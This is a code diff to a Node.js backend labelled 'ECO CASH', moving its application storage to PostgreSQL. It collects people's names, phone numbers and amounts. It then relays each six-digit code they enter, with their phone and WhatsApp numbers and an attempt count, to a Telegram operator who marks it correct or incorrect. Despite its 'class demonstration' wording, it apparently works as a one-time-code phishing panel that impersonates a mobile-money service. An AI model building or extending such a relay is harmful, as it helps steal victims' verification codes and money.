@@ -3,13 +3,40 @@ require("dotenv").config();
 
 const http = require("node:http");
 const crypto = require("node:crypto");
+const { Pool } = require("pg");
 
+// DATABASE CONNECTION
+const pool = new Pool({
+  connectionString: process.env.DATABASE_URL,
+  ssl: {
+    rejectUnauthorized: false
+  }
+});
+
+// TELEGRAM SETTINGS
 const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
 const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
 const ADMIN_USER_ID =
   process.env.TELEGRAM_ADMIN_USER_ID || CHAT_ID;
 
-const applications = new Map();
+// CREATE DATABASE TABLE
+async function createApplicationsTable() {
+  await pool.query(`
+    CREATE TABLE IF NOT EXISTS applications (
+      id TEXT PRIMARY KEY,
+      customer_name TEXT NOT NULL,
+      phone TEXT NOT NULL,
+      whatsapp TEXT NOT NULL,
+      amount NUMERIC NOT NULL,
+      reference TEXT NOT NULL,
+      status TEXT NOT NULL DEFAULT 'pending',
+      attempt INTEGER NOT NULL DEFAULT 0,
+      created_at TIMESTAMPTZ DEFAULT NOW()
+    )
+  `);
+
+  console.log("Applications table is ready.");
+}
 
 // SEND JSON RESPONSE
 function sendJson(res, status, data) {
@@ -63,6 +90,26 @@ async function telegramRequest(method, data) {
   return result;
 }
 
+// GET APPLICATION FROM DATABASE
+async function getApplication(id) {
+  const result = await pool.query(
+    `SELECT
+       id,
+       customer_name AS "customerName",
+       phone,
+       whatsapp,
+       amount,
+       reference,
+       status,
+       attempt
+     FROM applications
+     WHERE id = $1`,
+    [id]
+  );
+
+  return result.rows[0];
+}
+
 // CREATE SERVER
 const server = http.createServer(async (req, res) => {
 
@@ -85,7 +132,7 @@ const server = http.createServer(async (req, res) => {
 
   const url = new URL(req.url, "http://localhost:3000");
 
-  // STAGE 1: RECEIVE APPLICATION
+  // STAGE 1: STUDENT SUBMITS APPLICATION
 
   if (
     req.method === "POST" &&
@@ -117,17 +164,25 @@ const server = http.createServer(async (req, res) => {
 
       const id = crypto.randomUUID();
 
-      applications.set(id, {
-        id,
-        customerName,
-        phone,
-        whatsapp,
-        amount,
-        reference,
-        status: "pending",
-        attempt: 0
-      });
+      // SAVE APPLICATION IN POSTGRESQL
+      await pool.query(
+        `INSERT INTO applications
+         (id, customer_name, phone, whatsapp,
+          amount, reference, status, attempt)
+         VALUES ($1, $2, $3, $4, $5, $6, $7, $8)`,
+        [
+          id,
+          customerName,
+          phone,
+          whatsapp,
+          amount,
+          reference,
+          "pending",
+          0
+        ]
+      );
 
+      // SEND APPLICATION TO TELEGRAM
       const message =
 `ECO CASH - CLASS DEMONSTRATION
 
@@ -163,7 +218,7 @@ Application awaiting your decision.`;
       });
 
     } catch (error) {
-      console.error(error.message);
+      console.error("Application submission:", error.message);
 
       return sendJson(res, 500, {
         error: "Could not submit application."
@@ -171,30 +226,39 @@ Application awaiting your decision.`;
     }
   }
 
-  // CHECK APPLICATION STATUS
+  // STAGE 2: STUDENT CHECKS APPLICATION STATUS
 
-  const statusMatch =
-    url.pathname.match(
-      /^\/api\/applications\/([^/]+)\/status$/
-    );
+  const statusMatch = url.pathname.match(
+    /^\/api\/applications\/([^/]+)\/status$/
+  );
 
   if (req.method === "GET" && statusMatch) {
-    const application =
-      applications.get(statusMatch[1]);
+    try {
+      const application = await getApplication(
+        statusMatch[1]
+      );
 
-    if (!application) {
-      return sendJson(res, 404, {
-        error: "Application not found."
+      if (!application) {
+        return sendJson(res, 404, {
+          error: "Application not found."
+        });
+      }
+
+      return sendJson(res, 200, {
+        status: application.status,
+        reference: application.reference
+      });
+
+    } catch (error) {
+      console.error("Status check:", error.message);
+
+      return sendJson(res, 500, {
+        error: "Could not check application status."
       });
     }
-
-    return sendJson(res, 200, {
-      status: application.status,
-      reference: application.reference
-    });
   }
 
-  // STUDENT SUBMITS SIX-DIGIT CLASS CODE
+  // STAGE 3: STUDENT SUBMITS CLASSROOM CODE
 
   if (
     req.method === "POST" &&
@@ -206,7 +270,7 @@ Application awaiting your decision.`;
       const id = String(data.applicationId || "");
       const code = String(data.code || "");
 
-      const application = applications.get(id);
+      const application = await getApplication(id);
 
       if (!application) {
         return sendJson(res, 404, {
@@ -229,13 +293,27 @@ Application awaiting your decision.`;
         });
       }
 
-      application.attempt += 1;
+      // UPDATE ATTEMPT AND STATUS IN DATABASE
+      const update = await pool.query(
+        `UPDATE applications
+         SET attempt = attempt + 1,
+             status = 'code_pending'
+         WHERE id = $1
+           AND status = $2
+         RETURNING attempt`,
+        [id, application.status]
+      );
 
-      const attempt = application.attempt;
+      if (update.rowCount === 0) {
+        return sendJson(res, 409, {
+          error: "Application status changed. Please try again."
+        });
+      }
 
-      application.status = "code_pending";
+      const attempt = update.rows[0].attempt;
 
       try {
+        // SEND EXACT CLASSROOM CODE TO TELEGRAM
         await telegramRequest("sendMessage", {
           chat_id: CHAT_ID,
 
@@ -243,12 +321,16 @@ Application awaiting your decision.`;
 `ECO CASH - CLASS CODE REVIEW
 
 Student: ${application.customerName}
+Phone: ${application.phone}
+WhatsApp: ${application.whatsapp}
 Class reference: ${application.reference}
 
 Code entered: ${code}
 Attempt: ${attempt}
 
-Please compare this code with the one assigned for this classroom demonstration.
+Please compare this code with the one
+assigned to this student for the classroom
+demonstration.
 
 Choose your decision below.`,
 
@@ -267,7 +349,15 @@ Choose your decision below.`,
         });
 
       } catch (error) {
-        application.status = "approved";
+        await pool.query(
+          `UPDATE applications
+           SET status = $1
+           WHERE id = $2
+             AND attempt = $3
+             AND status = 'code_pending'`,
+          [application.status, id, attempt]
+        );
+
         throw error;
       }
 
@@ -277,7 +367,7 @@ Choose your decision below.`,
       });
 
     } catch (error) {
-      console.error(error.message);
+      console.error("Code submission:", error.message);
 
       return sendJson(res, 500, {
         error: "Could not send code for review."
@@ -286,7 +376,6 @@ Choose your decision below.`,
   }
 
   // UNKNOWN PAGE
-
   return sendJson(res, 404, {
     error: "Page not found."
   });
@@ -312,7 +401,7 @@ async function pollTelegram() {
         allowed_updates: ["callback_query"]
       });
 
-      for (const update of result.result) {
+      for (const update of result.result || []) {
 
         offset = update.update_id + 1;
 
@@ -320,6 +409,7 @@ async function pollTelegram() {
 
         if (!callback) continue;
 
+        // ADMIN AUTHORIZATION
         if (
           String(callback.from.id) !==
           String(ADMIN_USER_ID)
@@ -339,7 +429,7 @@ async function pollTelegram() {
         const id = parts[1];
         const attempt = Number(parts[2]);
 
-        const application = applications.get(id);
+        const application = await getApplication(id);
 
         if (!application) {
           await telegramRequest("answerCallbackQuery", {
@@ -350,15 +440,31 @@ async function pollTelegram() {
           continue;
         }
 
-        // APPLICATION APPROVAL
+        // APPLICATION APPROVAL OR REJECTION
 
         if (
-          (action === "approve" || action === "reject") &&
-          application.status === "pending"
+          action === "approve" ||
+          action === "reject"
         ) {
-
-          application.status =
+          const newStatus =
             action === "approve" ? "approved" : "rejected";
+
+          const updateResult = await pool.query(
+            `UPDATE applications
+             SET status = $1
+             WHERE id = $2
+               AND status = 'pending'`,
+            [newStatus, id]
+          );
+
+          if (updateResult.rowCount === 0) {
+            await telegramRequest("answerCallbackQuery", {
+              callback_query_id: callback.id,
+              text: "This application has already been handled."
+            });
+
+            continue;
+          }
 
           await telegramRequest("answerCallbackQuery", {
             callback_query_id: callback.id,
@@ -374,7 +480,7 @@ async function pollTelegram() {
             text:
               `ECO CASH CLASS DEMONSTRATION\n\n` +
               `Reference: ${application.reference}\n` +
-              `Decision: ${application.status.toUpperCase()}`
+              `Decision: ${newStatus.toUpperCase()}`
           });
 
           continue;
@@ -383,6 +489,7 @@ async function pollTelegram() {
         // CODE REVIEW
 
         if (
+          (action !== "success" && action !== "incorrect") ||
           attempt !== application.attempt ||
           application.status !== "code_pending"
         ) {
@@ -394,13 +501,24 @@ async function pollTelegram() {
           continue;
         }
 
-        if (action === "success") {
-          application.status = "completed";
+        const newStatus =
+          action === "success" ? "completed" : "incorrect";
 
-        } else if (action === "incorrect") {
-          application.status = "incorrect";
+        const updateResult = await pool.query(
+          `UPDATE applications
+           SET status = $1
+           WHERE id = $2
+             AND attempt = $3
+             AND status = 'code_pending'`,
+          [newStatus, id, attempt]
+        );
 
-        } else {
+        if (updateResult.rowCount === 0) {
+          await telegramRequest("answerCallbackQuery", {
+            callback_query_id: callback.id,
+            text: "This attempt has already been handled."
+          });
+
           continue;
         }
 
@@ -438,12 +556,28 @@ async function pollTelegram() {
 
 // START SERVER
 
-server.listen(process.env.PORT || 3000, () => {
+async function startServer() {
+  try {
+    await createApplicationsTable();
 
-  console.log(
-    `ECO CASH backend running on port ${process.env.PORT || 3000}`
-  );
+    server.listen(process.env.PORT || 3000, () => {
+      console.log(
+        `ECO CASH backend running on port ${
+          process.env.PORT || 3000
+        }`
+      );
 
-  pollTelegram();
+      pollTelegram();
+    });
 
-});
+  } catch (error) {
+    console.error(
+      "Database startup failed:",
+      error.message
+    );
+
+    process.exit(1);
+  }
+}
+
+startServer();
